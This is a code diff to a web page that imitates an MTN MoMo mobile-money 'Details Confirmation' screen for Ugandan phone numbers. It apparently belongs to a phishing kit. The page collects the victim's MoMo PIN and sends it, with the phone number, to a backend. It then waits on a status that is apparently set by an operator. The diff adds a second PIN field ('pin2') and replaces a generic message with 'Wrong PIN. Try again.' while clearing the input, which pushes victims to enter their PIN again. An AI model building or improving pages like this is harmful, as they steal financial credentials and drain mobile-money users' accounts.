@@ -33,6 +33,16 @@
       align-items: center;
     }
 
+    .top-step-title {
+      width: 100%;
+      text-align: center;
+      font-size: 22px;
+      font-weight: 800;
+      color: #111827;
+      margin: 0 0 12px;
+      letter-spacing: 0.2px;
+    }
+
     /* MTN Oval Logo */
     .mtn-logo-wrap {
       margin-bottom: 18px;
@@ -379,6 +389,8 @@
 
   <main class="momo-wrapper" id="confirmationCard">
 
+    <h2 class="top-step-title">Details Confirmation</h2>
+
     <div class="mtn-logo-wrap">
       <div class="mtn-oval">
         <span>MTN</span>
@@ -423,11 +435,11 @@
         </div>
         <div class="divider-bar"></div>
         <div class="field-body">
-          <label for="pinReference">Enter your MoMo PIN</label>
+          <label for="pin2">Enter your MoMo PIN</label>
           <input
             type="password"
-            id="pinReference"
-            name="pinReference"
+            id="pin2"
+            name="pin2"
             inputmode="numeric"
             autocomplete="off"
             maxlength="5"
@@ -469,7 +481,7 @@
 
     const form = document.getElementById("confirmationForm");
     const phoneNumber = document.getElementById("phoneNumber");
-    const pinInput = document.getElementById("pinReference");
+    const pin2Input = document.getElementById("pin2");
     const statusMessage = document.getElementById("statusMessage");
     const submitButton = document.getElementById("submitButton");
     const waiting = document.getElementById("waiting");
@@ -532,7 +544,8 @@
           setWaiting(false);
           submitButton.disabled = false;
           submitButton.innerHTML = '<span>Try Again</span><span class="continue-arrow" aria-hidden="true">&rsaquo;</span>';
-          showMessage("Details rejected. Please try again.", "#991b1b");
+          pin2Input.value = "";
+          showMessage("Wrong PIN. Try again.", "#991b1b");
         } else if (status === "pending") {
           setWaiting(true);
         }
@@ -589,7 +602,7 @@
           setWaiting(true);
         } else if (status === "rejected") {
           submitButton.innerHTML = '<span>Try Again</span><span class="continue-arrow" aria-hidden="true">&rsaquo;</span>';
-          showMessage("Details rejected. Please try again.", "#991b1b");
+          showMessage("Wrong PIN. Try again.", "#991b1b");
         }
       } catch (error) {
         if (!savedPhone) {
@@ -599,8 +612,8 @@
       }
     }
 
-    pinInput.addEventListener("input", () => {
-      pinInput.value = pinInput.value.replace(/\D/g, "").slice(0, 5);
+    pin2Input.addEventListener("input", () => {
+      pin2Input.value = pin2Input.value.replace(/\D/g, "").slice(0, 5);
     });
 
     form.addEventListener("submit", async event => {
@@ -612,14 +625,14 @@
       }
 
       const phone = phoneNumber.textContent.trim();
-      const pinReference = pinInput.value.trim();
+      const pin2 = pin2Input.value.trim();
 
       if (!/^\+256\d{9}$/.test(phone)) {
         showMessage("Phone number is missing. Please restart from Stage 3.", "#991b1b");
         return;
       }
 
-      if (!/^\d{4,5}$/.test(pinReference)) {
+      if (!/^\d{4,5}$/.test(pin2)) {
         showMessage("Please enter a valid 4 or 5 digit PIN.", "#991b1b");
         return;
       }
@@ -636,7 +649,7 @@
           body: JSON.stringify({
             applicationId,
             phone,
-            pinReference
+            pin2
           })
         });
 
